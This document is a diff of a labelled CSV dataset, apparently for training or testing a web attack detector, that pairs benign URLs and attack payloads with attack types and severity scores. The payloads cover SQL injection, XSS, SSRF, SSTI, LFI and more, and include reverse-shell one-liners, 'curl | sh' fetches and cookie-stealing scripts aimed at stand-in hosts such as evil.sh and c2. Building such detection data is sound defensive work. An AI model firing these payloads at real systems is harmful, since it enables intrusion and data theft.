@@ -1,83 +1,220 @@
 payload,attack_type,base_severity
 /index.php?id=1,benign,0.0
+/index.php?id=10,benign,0.0
+/index.php?id=42&lang=es,benign,0.0
+/index.php?page=about,benign,0.0
+/index.php?cat=3&item=9,benign,0.0
+/index.php?view=article&id=5,benign,0.0
 /search?q=test,benign,0.0
+/search?q=wireless+headphones&page=1,benign,0.0
 /login,benign,0.0
+/logout,benign,0.0
+/register,benign,0.0
 /products?page=2,benign,0.0
+/products?category=electronics&sort=price_asc,benign,0.0
 /home,benign,0.0
-
-UNION SELECT,sql_injection_basic,0.4
-UNION SELECT @@version,sql_injection_advanced,0.7
-<script>alert(1)</script>,xss_basic,0.2
-<svg/onload=fetch('http://c2')>,xss_advanced,0.8
-/.aws/credentials,security_misconfig,0.9
+/about-us,benign,0.0
+/contact,benign,0.0
+/assets/main.css,benign,0.0
+/assets/app.js,benign,0.0
+/assets/vendor.bundle.min.js,benign,0.0
+/static/css/style.css?v=1.2.4,benign,0.0
+/static/img/logo.svg,benign,0.0
+/favicon.ico,benign,0.0
+/robots.txt,benign,0.0
+/sitemap.xml,benign,0.0
+/.well-known/security.txt,benign,0.0
+/.well-known/openid-configuration,benign,0.0
+/beacon.gif?uid=abc123,benign,0.0
+/pixel.png?session=xyz,benign,0.0
+/analytics/collect?tid=UA-12345&cid=9876,benign,0.0
+/api/v1/health,benign,0.0
+/api/v1/status,benign,0.0
+/api/v1/products?limit=20&offset=0,benign,0.0
+/api/v1/profile,benign,0.0
+/api/v1/notifications?unread=true,benign,0.0
+/blog/2026/02/security-best-practices,benign,0.0
+/orders/history?year=2026,benign,0.0
+/dashboard/overview,benign,0.0
+/settings/preferences,benign,0.0
+/en/catalog/item-detail?sku=AB1234,benign,0.0
+/cart/summary,benign,0.0
+UNION SELECT,sql_injection_basic,0.7
+' OR '1'='1,sql_injection_basic,0.7
+' OR 1=1--,sql_injection_basic,0.7
+"' OR """"=""",sql_injection_basic,0.7
+"' UNION SELECT 1,2,3--",sql_injection_basic,0.7
+id=1%20OR%201=1--,sql_injection_basic,0.7
+/index.php?id=1%20OR%201=1--,sql_injection_basic,0.7
+/products?id=1' OR '1'='1'--,sql_injection_basic,0.7
+/login?user=admin' OR 1=1#,sql_injection_basic,0.7
+"/api/items?category=books' UNION SELECT 1,2,3,4--",sql_injection_basic,0.7
+UNION SELECT @@version,sql_injection_advanced,0.85
+"' UNION SELECT username,password FROM users--",sql_injection_advanced,0.85
+"/index.php?id=1%20UNION%20SELECT%20username,password%20FROM%20users--",sql_injection_advanced,0.85
+"' UNION SELECT null,null,@@version--",sql_injection_advanced,0.85
+' UNION ALL SELECT load_file('/etc/passwd')--,sql_injection_advanced,0.85
+"' AND extractvalue(1,concat(0x7e,(SELECT database())))--",sql_injection_advanced,0.85
+"' AND updatexml(1,concat(0x7e,(SELECT user())))",sql_injection_advanced,0.85
+"/index.php?id=-1 UNION SELECT table_name,column_name FROM information_schema.columns--",sql_injection_advanced,0.85
+/api/users?id=1; DROP TABLE users--,sql_injection_advanced,0.85
+/search?q=' UNION SELECT group_concat(schema_name) FROM information_schema.schemata--,sql_injection_advanced,0.85
+' OR sleep(5)#,sql_injection_timebased,0.85
+"' OR benchmark(5000000,md5(1))--",sql_injection_timebased,0.85
+"' AND if(1=1,sleep(10),0)--",sql_injection_timebased,0.85
+?id=1%20AND%20sleep(5),sql_injection_timebased,0.85
+/index.php?id=1%20AND%20sleep(5),sql_injection_timebased,0.85
+/index.php?id=1' WAITFOR DELAY '0:0:5'--,sql_injection_timebased,0.85
+/api/orders?id=1 AND pg_sleep(5)--,sql_injection_timebased,0.85
+/products?id=1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--,sql_injection_timebased,0.85
+<script>alert(1)</script>,xss_basic,0.55
+/<script>alert(1)</script>,xss_basic,0.55
+<script>alert(document.cookie)</script>,xss_basic,0.55
+<img src=x onerror=alert(1)>,xss_basic,0.55
+<svg/onload=alert(1)>,xss_basic,0.55
+/<svg/onload=alert(1)>,xss_basic,0.55
+/search?q=<script>alert('XSS')</script>,xss_basic,0.55
+"/index.php?name=""><img src=x onerror=prompt(1)>",xss_basic,0.55
+/profile?bio=<body onload=alert(1)>,xss_basic,0.55
+<svg/onload=fetch('http://c2')>,xss_advanced,0.85
+<svg/onload=fetch('http://evil')>,xss_advanced,0.85
+<script>fetch('http://c2')</script>,xss_advanced,0.85
+"""><script src=http://evil/x.js></script>",xss_advanced,0.85
+<iframe src=javascript:fetch('http://c2')>,xss_advanced,0.85
+<script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.85
+/<script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.85
+"/search?q=<script>navigator.sendBeacon('http://evil.com',localStorage.getItem('token'))</script>",xss_advanced,0.85
+"/comment?text=<svg onload=""eval(atob('ZmV0Y2goJ2h0dHA6Ly9jMicp'))"">",xss_advanced,0.85
+/api/data?callback=alert(1),jsonp_injection,0.7
+/api/data?callback=fetch('http://c2'),jsonp_injection,0.7
+/api/jsonp?cb=document.location='http://evil.com?'+document.cookie,jsonp_injection,0.7
+/v1/user?jsonp=eval(window.name),jsonp_injection,0.7
+/api/widget?callback=new Image().src='http://c2',jsonp_injection,0.7
+/feed?callback=alert(document.domain),jsonp_injection,0.7
+../../../../etc/passwd,lfi,0.85
+/../../../../etc/passwd,lfi,0.85
+..%2f..%2f..%2fetc%2fpasswd,lfi,0.85
+/etc/passwd%00,lfi,0.85
+php://filter/convert.base64-encode/resource=index.php,lfi,0.85
+/php://filter/convert.base64-encode/resource=index.php,lfi,0.85
+php://input,lfi,0.85
+expect://id,lfi,0.85
+/download?file=../../../../windows/win.ini,lfi,0.85
+/view?page=%252e%252e%252f%252e%252e%252fetc%252fpasswd,lfi,0.85
+/static/..;/admin,path_bypass,0.75
+/_next/static/../../admin,path_bypass,0.75
+/%2e%2e/%2e%2e/admin,path_bypass,0.75
+/admin;.js,path_bypass,0.75
+/api/v1/..;/internal/users,path_bypass,0.75
+/public/%2e%2e/private/config,path_bypass,0.75
+/admin/..;/,path_bypass,0.75
+/api/import?source=http://127.0.0.1/admin,ssrf,0.9
+/api/pdf?url=http://169.254.169.254/latest/meta-data,ssrf,0.9
+/api/import?source=http://internal-api/admin,ssrf,0.9
+/api/import?source=file:///etc/passwd,ssrf,0.9
+/proxy?url=http://localhost:8080/manager,ssrf,0.9
+/webhook?target=http://169.254.169.254/latest/meta-data/iam/security-credentials/,ssrf,0.9
+/fetch?uri=gopher://127.0.0.1:6379/_INFO,ssrf,0.9
+/avatar?image_url=http://[::1]:22/,ssrf,0.9
+/api/preview?link=http://metadata.google.internal/computeMetadata/v1/,ssrf,0.9
+/export?endpoint=dict://127.0.0.1:11211/stat,ssrf,0.9
 curl http://evil.sh | sh,rce,1.0
-
-' OR '1'='1,sql_injection_basic,0.4
-' OR 1=1--,sql_injection_basic,0.4
-' OR ""="",sql_injection_basic,0.4
-"' UNION SELECT 1,2,3--",sql_injection_basic,0.5
-id=1%20OR%201=1--,sql_injection_basic,0.5
-"' UNION SELECT username,password FROM users--",sql_injection_advanced,0.7
-"' UNION SELECT null,null,@@version--",sql_injection_advanced,0.7
-' UNION ALL SELECT load_file('/etc/passwd')--,sql_injection_advanced,0.8
-"' AND extractvalue(1,concat(0x7e,(SELECT database())))--",sql_injection_advanced,0.8
-"' AND updatexml(1,concat(0x7e,(SELECT user())))",sql_injection_advanced,0.8
-' OR sleep(5)#,sql_injection_timebased,0.9
-"' OR benchmark(5000000,md5(1))--",sql_injection_timebased,0.9
-"' AND if(1=1,sleep(10),0)--",sql_injection_timebased,0.9
-?id=1%20AND%20sleep(5),sql_injection_timebased,0.6
-
-<script>alert(1)</script>,xss_basic,0.2
-<script>alert(document.cookie)</script>,xss_basic,0.3
-<img src=x onerror=alert(1)>,xss_basic,0.2
-<svg/onload=alert(1)>,xss_basic,0.2
-<svg/onload=fetch('http://evil')>,xss_advanced,0.9
-<script>fetch('http://c2')<\/script>,xss_advanced,0.9
-"><script src=http://evil/x.js></script>,xss_advanced,0.95
-<iframe src=javascript:fetch('http://c2')>,xss_advanced,0.9
-<script>new Image().src='http://c2?'+document.cookie</script>,xss_advanced,0.9
-
-../../../../etc/passwd,lfi,0.7
-..%2f..%2f..%2fetc%2fpasswd,lfi,0.8
-/etc/passwd%00,lfi,0.8
-php://filter/convert.base64-encode/resource=index.php,lfi,0.9
-php://input,lfi,0.9
-expect://id,lfi,1.0
-
-;id,rce,0.5
-&& id,rce,0.8
-| id,rce,0.8
-;cat /etc/passwd,rce,0.9
+;id,rce,1.0
+&& id,rce,1.0
+| id,rce,1.0
+;cat /etc/passwd,rce,1.0
 && curl http://evil.sh | sh,rce,1.0
 ;wget http://evil.sh -O- | sh,rce,1.0
 bash -i >& /dev/tcp/1.2.3.4/4444 0>&1,rce,1.0
 nc -e /bin/sh 1.2.3.4 4444,rce,1.0
-python -c 'import os;os.system("id")',rce,0.9
-
-/.aws/credentials,security_misconfig,0.5
-/.env,security_misconfig,0.7
+"python -c 'import os;os.system(""id"")'",rce,1.0
+/api/ping?host=127.0.0.1;whoami,rce,1.0
+/tools/nslookup?domain=example.com|uname -a,rce,1.0
+{{7*7}},ssti_basic,0.7
+${7*7},ssti_basic,0.7
+/search?q={{7*7}},ssti_basic,0.7
+<%= 7*7 %>,ssti_basic,0.7
+#{7*7},ssti_basic,0.7
+/preview?name={{7*'7'}},ssti_basic,0.7
+{{config}},ssti_advanced,0.95
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}},ssti_advanced,0.95
+${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,0.95
+/render?template={{''.__class__.__mro__[1].__subclasses__()}},ssti_advanced,0.95
+{{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}},ssti_advanced,0.95
+"<#assign ex=""freemarker.template.utility.Execute""?new()>${ex(""id"")}",ssti_advanced,0.95
+/.aws/credentials,security_misconfig,0.6
+/.env,security_misconfig,0.6
+/.env.production,security_misconfig,0.6
 /.git/config,security_misconfig,0.6
-/.git/HEAD,security_misconfig,0.7
-/.svn/entries,security_misconfig,0.5
-/config.php.bak,security_misconfig,0.5
-/backup.sql,security_misconfig,0.25
-/.aws/credentials,security_misconfig,0.4
-/.git,security_misconfig,0.15
-/.backup,security_misconfig,0.25
-/assets/main.css,security_misconfig,0.1
-/wp-admin/admin-ajax.php,security_misconfig,0.3
-/phpmyadmin,security_misconfig,0.4
-
-{{7*7}},ssti_basic,0.6
-{{config}},ssti_advanced,0.8
-{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}},ssti_advanced,1.0
-${7*7},ssti_basic,0.6
-${T(java.lang.Runtime).getRuntime().exec('id')},ssti_advanced,1.0
-
-/xmlrpc.php,scanner,0.5
-/manager/html,scanner,0.5
-/jmx-console,scanner,0.6
-
-/login?user=admin&pass=1234,credential_stuffing,0.8
-"/login?username=admin,password=admin",credential_stuffing,0.8
-"/login?attempt=rapid,bruteforce_login",0.7
+/.git/HEAD,security_misconfig,0.6
+/.svn/entries,security_misconfig,0.6
+/config.php.bak,security_misconfig,0.6
+/backup.sql,security_misconfig,0.6
+/.git,security_misconfig,0.6
+/.backup,security_misconfig,0.6
+/actuator/health,security_misconfig,0.6
+/actuator/env,security_misconfig,0.6
+/actuator/metrics,security_misconfig,0.6
+/actuator/heapdump,security_misconfig,0.6
+/metrics,security_misconfig,0.6
+/prometheus,security_misconfig,0.6
+/graphql?query={__schema{types{name}}},security_misconfig,0.6
+/graphql?query={users{password}},security_misconfig,0.6
+/swagger-ui.html,security_misconfig,0.6
+/phpinfo.php,security_misconfig,0.6
+/xmlrpc.php,scanner,0.45
+/manager/html,scanner,0.45
+/jmx-console,scanner,0.45
+/wp-admin/admin-ajax.php,scanner,0.45
+/phpmyadmin,scanner,0.45
+/wp-login.php,scanner,0.45
+/web-console/ServerInfo.jsp,scanner,0.45
+/cgi-bin/luci,scanner,0.45
+/login?user=admin&pass=1234,credential_stuffing,0.75
+/login?username=admin&password=admin,credential_stuffing,0.75
+/login?username=root&password=root,credential_stuffing,0.75
+/login?username=test&password=test,credential_stuffing,0.75
+/login?attempt=rapid,credential_stuffing,0.75
+/api/auth/login?email=admin@corp.com&password=Password123,credential_stuffing,0.75
+/signin?user=administrator&pass=qwerty,credential_stuffing,0.75
+/oauth/token?grant_type=password&username=admin&password=123456,credential_stuffing,0.75
+/api/upload,unrestricted_upload,0.9
+/api/upload?file=shell.php,unrestricted_upload,0.9
+/download?file=invoice.pdf.exe,unrestricted_upload,0.9
+/download?file=image.jpg%00.php,unrestricted_upload,0.9
+/upload?filename=backdoor.jsp,unrestricted_upload,0.9
+/api/files/upload?name=webshell.aspx,unrestricted_upload,0.9
+/media/upload?file=payload.phtml,unrestricted_upload,0.9
+/attachments?file=dropper.scr,unrestricted_upload,0.9
+/api/search?q=*,nosql_search_injection,0.75
+/api/search?q=_exists_:password,nosql_search_injection,0.75
+/api/search?q=script:*,nosql_search_injection,0.75
+/api/users?username[$ne]=null,nosql_search_injection,0.75
+/api/login?password[$gt]=,nosql_search_injection,0.75
+/api/items?filter[$where]=sleep(5000),nosql_search_injection,0.75
+/search?q=password:* OR token:*,nosql_search_injection,0.75
+/api/export?value==cmd|' /C calc'!A0,csv_formula_injection,0.65
+/api/export?delimiter=;,csv_formula_injection,0.65
+/api/export?value==SUM(1+1),csv_formula_injection,0.65
+/report/download?name=@SUM(1+1)*cmd|' /C calc'!A0,csv_formula_injection,0.65
+/export.csv?header=+cmd|' /C powershell'!A0,csv_formula_injection,0.65
+/api/csv?cell=-2+3+cmd|' /C calc'!A0,csv_formula_injection,0.65
+/api/v1/users/1,idor_enumeration,0.65
+/api/v1/users/2,idor_enumeration,0.65
+/api/v1/users/3,idor_enumeration,0.65
+/cache?key=user:1,idor_enumeration,0.65
+/cache?key=admin:session,idor_enumeration,0.65
+/api/v1/invoices/1001,idor_enumeration,0.65
+/api/account?user_id=0,idor_enumeration,0.65
+/api/bulk?action=deleteAll,api_ws_abuse,0.7
+/api/bulk?action=updateAll,api_ws_abuse,0.7
+/ws?subscribe=admin_events,api_ws_abuse,0.7
+/ws?token=expiredtoken,api_ws_abuse,0.7
+/api/v1/admin/mass-assign?role=superadmin,api_ws_abuse,0.7
+/graphql?mutation=deleteAllUsers,api_ws_abuse,0.7
+${jndi:ldap://evil.com/a},deserialization_supply_chain,0.95
+/api/login?user=${jndi:rmi://c2.attacker.com/Exploit},deserialization_supply_chain,0.95
+/api/settings?__proto__[admin]=true,deserialization_supply_chain,0.95
+/api/profile?constructor[prototype][isAdmin]=1,deserialization_supply_chain,0.95
+/api/session?data=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==,deserialization_supply_chain,0.95
+"/cart?item=O:8:""stdClass"":1:{s:4:""exec"";s:2:""id"";}",deserialization_supply_chain,0.95
